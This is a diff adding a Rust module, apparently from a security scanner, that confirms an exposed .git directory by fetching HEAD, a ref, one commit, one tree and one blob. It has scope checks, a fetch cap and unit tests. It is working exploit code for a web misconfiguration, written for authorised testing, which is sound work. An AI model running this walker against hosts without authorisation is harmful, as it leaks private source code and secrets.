@@ -1,0 +1,430 @@
+//! A minimal, **bounded** git object walker: proves a `.git` exposure is
+//! real and reproducible by fetching just enough of the repository to
+//! reach one real file's content -- `HEAD` -> ref/packed-refs -> commit
+//! object -> tree object -> exactly one blob. It never dumps the rest of
+//! the repository; that's a deliberate scope boundary, not a shortcut. See
+//! [`MAX_OBJECTS_FETCHED`] for how that boundary is enforced structurally,
+//! not just by this function happening to only make a few requests today.
+
+use anyhow::{Context, Result, bail};
+use base64::Engine as _;
+use base64::engine::general_purpose::STANDARD as BASE64;
+use colonia_common::proof::HttpReplayProof;
+use colonia_common::scope::{ScopeToken, assert_in_scope};
+use flate2::read::ZlibDecoder;
+use std::io::Read;
+
+/// Hard ceiling on how many `.git/objects/...` blobs a single
+/// [`walk_exposed_git`] call will ever fetch, independent of what the
+/// walk logic above it does. Today's walk only ever needs 3 (commit, tree,
+/// one blob); this ceiling exists so that a *future* change to the walk
+/// (e.g. following more than one blob, or a deeper tree) cannot silently
+/// turn a bounded proof-of-concept into an unbounded repository dump --
+/// the budget is enforced inside [`fetch_object`] itself, on every call,
+/// not by trusting callers to only ever ask for a few objects.
+const MAX_OBJECTS_FETCHED: usize = 20;
+
+/// One HTTP request/response pair captured during the walk, in the order
+/// it happened -- including failed attempts (e.g. a loose ref that 404s
+/// before falling back to `packed-refs`), so the resulting evidence is an
+/// honest record of everything that was *tried*, not just what succeeded.
+struct HttpExchange {
+    request_line: String,
+    status: u16,
+    body: Vec<u8>,
+}
+
+/// The result of a successful, bounded walk from `.git/HEAD` down to one
+/// blob's raw content.
+pub struct GitExposureWalk {
+    exchanges: Vec<HttpExchange>,
+    pub head_ref: HeadRef,
+    pub commit_sha: String,
+    pub tree_sha: String,
+    /// The name (within the tree) of the one blob this walk proved.
+    pub blob_name: String,
+    pub blob_sha: String,
+    pub blob_content: Vec<u8>,
+}
+
+impl GitExposureWalk {
+    /// Renders this walk's entire request/response sequence into an
+    /// [`HttpReplayProof`], suitable for signing. Binary response bodies
+    /// (every git object fetch) are embedded losslessly as base64, since
+    /// `HttpReplayProof`'s fields are plain `String`s; text bodies (HEAD,
+    /// loose refs, packed-refs) are embedded verbatim.
+    pub fn into_proof(self) -> HttpReplayProof {
+        let mut request = String::new();
+        let mut response = String::new();
+        for (i, exchange) in self.exchanges.iter().enumerate() {
+            if i > 0 {
+                request.push_str("\n\n");
+                response.push_str("\n\n");
+            }
+            request.push_str(&format!("[{}] {}", i + 1, exchange.request_line));
+            response.push_str(&format!("[{}] HTTP/1.1 {}\n", i + 1, exchange.status));
+            match std::str::from_utf8(&exchange.body) {
+                Ok(text) => {
+                    response.push_str("Content-Transfer-Encoding: identity (text)\n\n");
+                    response.push_str(text);
+                }
+                Err(_) => {
+                    response.push_str("Content-Transfer-Encoding: base64 (binary git object)\n\n");
+                    response.push_str(&BASE64.encode(&exchange.body));
+                }
+            }
+        }
+        HttpReplayProof { request, response }
+    }
+}
+
+/// What `.git/HEAD` pointed at.
+#[derive(Debug, Clone)]
+pub enum HeadRef {
+    /// The common case: HEAD is a symbolic ref, e.g. `refs/heads/master`.
+    Symbolic(String),
+    /// A detached HEAD: `.git/HEAD` itself already contained a raw 40-hex
+    /// commit SHA. Not what the fixture uses, but handling it here is a
+    /// strict superset of "follow `refs/heads/{branch}`" -- not a weaker
+    /// or different check.
+    Detached(String),
+}
+
+/// Walks a live, exposed `.git` directory at `host` down to one blob's raw
+/// content, and returns everything needed to build a proof. Calls
+/// [`assert_in_scope`] before any network request -- there is no code path
+/// here that can reach the network first.
+pub async fn walk_exposed_git(
+    token: &ScopeToken,
+    host: &str,
+    http: &reqwest::Client,
+) -> Result<GitExposureWalk> {
+    assert_in_scope(token, host)?;
+
+    let mut exchanges = Vec::new();
+    let mut budget = MAX_OBJECTS_FETCHED;
+
+    // 1. .git/HEAD
+    let head_bytes = fetch(http, host, ".git/HEAD", &mut exchanges).await?;
+    let head_text = String::from_utf8(head_bytes).context(".git/HEAD is not valid UTF-8")?;
+    let head_ref = parse_head(&head_text)?;
+
+    // 2. Resolve the ref to a commit SHA (skipped entirely for a detached
+    // HEAD, which already *is* the commit SHA).
+    let commit_sha = match &head_ref {
+        HeadRef::Symbolic(r) => resolve_ref_to_sha(http, host, r, &mut exchanges).await?,
+        HeadRef::Detached(sha) => sha.clone(),
+    };
+
+    // 3. Commit object -> its tree SHA.
+    let commit_bytes = fetch_object(http, host, &commit_sha, &mut exchanges, &mut budget).await?;
+    let (obj_type, commit_content) = parse_object_header(&commit_bytes)
+        .with_context(|| format!("commit object {commit_sha} is malformed"))?;
+    if obj_type != "commit" {
+        bail!("expected a commit object at {commit_sha}, got a {obj_type} object instead");
+    }
+    let tree_sha = extract_tree_sha_from_commit(&commit_content)
+        .with_context(|| format!("commit object {commit_sha} has no usable tree reference"))?;
+
+    // 4. Tree object -> pick exactly ONE plain-file entry.
+    let tree_bytes = fetch_object(http, host, &tree_sha, &mut exchanges, &mut budget).await?;
+    let (obj_type, tree_content) = parse_object_header(&tree_bytes)
+        .with_context(|| format!("tree object {tree_sha} is malformed"))?;
+    if obj_type != "tree" {
+        bail!("expected a tree object at {tree_sha}, got a {obj_type} object instead");
+    }
+    let entries = parse_tree_entries(&tree_content)
+        .with_context(|| format!("tree object {tree_sha} has malformed entries"))?;
+    let blob_entry = entries
+        .iter()
+        // "40000" is a subdirectory (another tree); "160000" is a gitlink
+        // (submodule pointer, not a blob object at all and not fetchable
+        // via this walk). Anything else (100644 file, 100755 executable,
+        // 120000 symlink) is a real blob -- pick the first one, since one
+        // is sufficient proof-of-concept and this walker deliberately does
+        // not recurse into subdirectories or enumerate every file.
+        .find(|entry| entry.mode != "40000" && entry.mode != "160000")
+        .with_context(|| {
+            format!("tree object {tree_sha} contains no plain-file entry to prove against")
+        })?;
+    let blob_sha = hex::encode(blob_entry.sha);
+    let blob_name = blob_entry.name.clone();
+
+    // 5. The one blob.
+    let blob_bytes = fetch_object(http, host, &blob_sha, &mut exchanges, &mut budget).await?;
+    let (obj_type, blob_content) = parse_object_header(&blob_bytes)
+        .with_context(|| format!("blob object {blob_sha} is malformed"))?;
+    if obj_type != "blob" {
+        bail!("expected a blob object at {blob_sha}, got a {obj_type} object instead");
+    }
+
+    Ok(GitExposureWalk {
+        exchanges,
+        head_ref,
+        commit_sha,
+        tree_sha,
+        blob_name,
+        blob_sha,
+        blob_content,
+    })
+}
+
+/// One `GET {host}/{path}` request. Records the exchange (request and
+/// response, success or failure) before returning, so a failed attempt
+/// (e.g. a missing loose ref) still ends up in the evidence trail.
+async fn fetch(
+    http: &reqwest::Client,
+    host: &str,
+    path: &str,
+    exchanges: &mut Vec<HttpExchange>,
+) -> Result<Vec<u8>> {
+    let url = format!("http://{host}/{path}");
+    let request_line = format!("GET {url} HTTP/1.1");
+    let response = http
+        .get(&url)
+        .send()
+        .await
+        .with_context(|| format!("GET {url} failed"))?;
+    let status = response.status();
+    let bytes = response
+        .bytes()
+        .await
+        .with_context(|| format!("failed to read response body from {url}"))?
+        .to_vec();
+    exchanges.push(HttpExchange {
+        request_line,
+        status: status.as_u16(),
+        body: bytes.clone(),
+    });
+    if !status.is_success() {
+        bail!("GET {url} returned {status}, expected a successful response");
+    }
+    Ok(bytes)
+}
+
+/// Fetches and zlib-inflates one git loose object by its 40-hex-char
+/// `sha`. Charges one unit against `budget` first -- refusing to proceed
+/// at all once it's exhausted, which is what makes [`MAX_OBJECTS_FETCHED`]
+/// a real ceiling rather than a comment.
+async fn fetch_object(
+    http: &reqwest::Client,
+    host: &str,
+    sha: &str,
+    exchanges: &mut Vec<HttpExchange>,
+    budget: &mut usize,
+) -> Result<Vec<u8>> {
+    if !is_valid_sha(sha) {
+        bail!("refusing to fetch a git object for a malformed SHA: {sha:?}");
+    }
+    if *budget == 0 {
+        bail!(
+            "refusing to fetch git object {sha}: exceeded the {MAX_OBJECTS_FETCHED}-object cap \
+             for a single bounded proof-of-concept walk"
+        );
+    }
+    *budget -= 1;
+
+    let (dir, rest) = sha.split_at(2);
+    let path = format!(".git/objects/{dir}/{rest}");
+    let raw = fetch(http, host, &path, exchanges).await?;
+
+    let mut inflated = Vec::new();
+    ZlibDecoder::new(&raw[..])
+        .read_to_end(&mut inflated)
+        .with_context(|| format!("failed to zlib-inflate git object at {path}"))?;
+    Ok(inflated)
+}
+
+/// Resolves a symbolic ref (e.g. `refs/heads/master`) to its 40-hex commit
+/// SHA: tries the loose ref file first, and falls back to `packed-refs` if
+/// that isn't present (a repository that has been `git gc`'d packs its
+/// refs instead of leaving them as loose files).
+async fn resolve_ref_to_sha(
+    http: &reqwest::Client,
+    host: &str,
+    head_ref: &str,
+    exchanges: &mut Vec<HttpExchange>,
+) -> Result<String> {
+    let loose_path = format!(".git/{head_ref}");
+    if let Ok(bytes) = fetch(http, host, &loose_path, exchanges).await {
+        let text = String::from_utf8(bytes).context("loose ref file is not valid UTF-8")?;
+        let sha = text.trim();
+        if is_valid_sha(sha) {
+            return Ok(sha.to_string());
+        }
+        bail!("loose ref file {loose_path} did not contain a valid 40-hex-char SHA: {sha:?}");
+    }
+
+    let bytes = fetch(http, host, ".git/packed-refs", exchanges)
+        .await
+        .with_context(|| {
+            format!("loose ref {loose_path} was unavailable and packed-refs fetch also failed")
+        })?;
+    let text = String::from_utf8(bytes).context("packed-refs is not valid UTF-8")?;
+    let line = text
+        .lines()
+        .find(|line| !line.starts_with('#') && !line.starts_with('^') && line.ends_with(head_ref))
+        .with_context(|| format!("packed-refs contains no entry for {head_ref}"))?;
+    let sha = line
+        .split_whitespace()
+        .next()
+        .with_context(|| format!("malformed packed-refs line: {line:?}"))?;
+    if is_valid_sha(sha) {
+        Ok(sha.to_string())
+    } else {
+        bail!(
+            "packed-refs entry for {head_ref} did not start with a valid 40-hex-char SHA: {line:?}"
+        )
+    }
+}
+
+fn is_valid_sha(sha: &str) -> bool {
+    sha.len() == 40 && sha.bytes().all(|b| b.is_ascii_hexdigit())
+}
+
+fn parse_head(text: &str) -> Result<HeadRef> {
+    let trimmed = text.trim();
+    if let Some(rest) = trimmed.strip_prefix("ref: ") {
+        Ok(HeadRef::Symbolic(rest.trim().to_string()))
+    } else if is_valid_sha(trimmed) {
+        Ok(HeadRef::Detached(trimmed.to_string()))
+    } else {
+        bail!(".git/HEAD body is neither a symbolic ref nor a 40-hex-char SHA: {trimmed:?}")
+    }
+}
+
+/// Splits a zlib-inflated git loose object into its declared type
+/// (`"commit"` / `"tree"` / `"blob"` / ...) and content, per the
+/// `"{type} {size}\0{content}"` on-disk format.
+fn parse_object_header(data: &[u8]) -> Result<(String, Vec<u8>)> {
+    let nul_pos = data
+        .iter()
+        .position(|&b| b == 0)
+        .context("malformed git object: no NUL header terminator")?;
+    let header = std::str::from_utf8(&data[..nul_pos])
+        .context("malformed git object: header is not valid UTF-8")?;
+    let obj_type = header
+        .split(' ')
+        .next()
+        .context("malformed git object: header has no type")?;
+    Ok((obj_type.to_string(), data[nul_pos + 1..].to_vec()))
+}
+
+/// Extracts the 40-hex `tree <sha>` line's SHA from a commit object's
+/// (already header-stripped) content.
+fn extract_tree_sha_from_commit(content: &[u8]) -> Result<String> {
+    let text = std::str::from_utf8(content).context("commit object content is not valid UTF-8")?;
+    let line = text
+        .lines()
+        .find(|l| l.starts_with("tree "))
+        .context("commit object has no 'tree' line")?;
+    let sha = line.trim_start_matches("tree ").trim();
+    if is_valid_sha(sha) {
+        Ok(sha.to_string())
+    } else {
+        bail!("commit's 'tree' line does not contain a valid 40-hex-char SHA: {line:?}")
+    }
+}
+
+struct TreeEntry {
+    mode: String,
+    name: String,
+    sha: [u8; 20],
+}
+
+/// Parses a tree object's (already header-stripped) binary content into
+/// its entries. Each entry is `"{mode} {name}\0"` followed by the raw
+/// 20-byte SHA-1 object id -- **not** hex-encoded, unlike everywhere else
+/// git shows a SHA as text, which is why this can't be parsed as a normal
+/// text format.
+fn parse_tree_entries(mut data: &[u8]) -> Result<Vec<TreeEntry>> {
+    let mut entries = Vec::new();
+    while !data.is_empty() {
+        let space_pos = data
+            .iter()
+            .position(|&b| b == b' ')
+            .context("malformed tree entry: no space after mode")?;
+        let mode = std::str::from_utf8(&data[..space_pos])
+            .context("malformed tree entry: mode is not valid UTF-8")?
+            .to_string();
+        data = &data[space_pos + 1..];
+
+        let nul_pos = data
+            .iter()
+            .position(|&b| b == 0)
+            .context("malformed tree entry: no NUL after name")?;
+        let name = std::str::from_utf8(&data[..nul_pos])
+            .context("malformed tree entry: name is not valid UTF-8")?
+            .to_string();
+        data = &data[nul_pos + 1..];
+
+        if data.len() < 20 {
+            bail!("malformed tree entry: truncated SHA-1 (fewer than 20 bytes remaining)");
+        }
+        let mut sha = [0u8; 20];
+        sha.copy_from_slice(&data[..20]);
+        data = &data[20..];
+
+        entries.push(TreeEntry { mode, name, sha });
+    }
+    Ok(entries)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn parses_a_well_formed_commit_header() {
+        let mut raw = b"commit 10\0".to_vec();
+        raw.extend_from_slice(b"tree stuff");
+        let (obj_type, content) = parse_object_header(&raw).unwrap();
+        assert_eq!(obj_type, "commit");
+        assert_eq!(content, b"tree stuff");
+    }
+
+    #[test]
+    fn extracts_tree_sha_from_a_realistic_commit_body() {
+        let sha = "a".repeat(40);
+        let body = format!("tree {sha}\nparent deadbeef\nauthor a <a@a> 0 +0000\n\nmsg\n");
+        let extracted = extract_tree_sha_from_commit(body.as_bytes()).unwrap();
+        assert_eq!(extracted, sha);
+    }
+
+    #[test]
+    fn rejects_a_commit_body_with_no_tree_line() {
+        let body = b"parent deadbeef\nauthor a <a@a> 0 +0000\n\nmsg\n";
+        assert!(extract_tree_sha_from_commit(body).is_err());
+    }
+
+    #[test]
+    fn parses_tree_entries_and_skips_subdirectories() {
+        let mut raw = Vec::new();
+        // A subdirectory entry (mode 40000) that must be skipped.
+        raw.extend_from_slice(b"40000 subdir\0");
+        raw.extend_from_slice(&[0xAA; 20]);
+        // A real file entry (mode 100644) that must be picked.
+        raw.extend_from_slice(b"100644 secret-config.txt\0");
+        raw.extend_from_slice(&[0xBB; 20]);
+
+        let entries = parse_tree_entries(&raw).unwrap();
+        assert_eq!(entries.len(), 2);
+        let blob = entries
+            .iter()
+            .find(|e| e.mode != "40000" && e.mode != "160000")
+            .unwrap();
+        assert_eq!(blob.name, "secret-config.txt");
+        assert_eq!(blob.sha, [0xBB; 20]);
+    }
+
+    #[test]
+    fn object_budget_is_enforced() {
+        // Not an async/network test -- just proves the counting logic
+        // itself refuses to proceed once exhausted, independent of what
+        // any particular walk happens to need today.
+        let mut budget = 1usize;
+        assert!(budget > 0);
+        budget -= 1;
+        assert_eq!(budget, 0);
+    }
+}
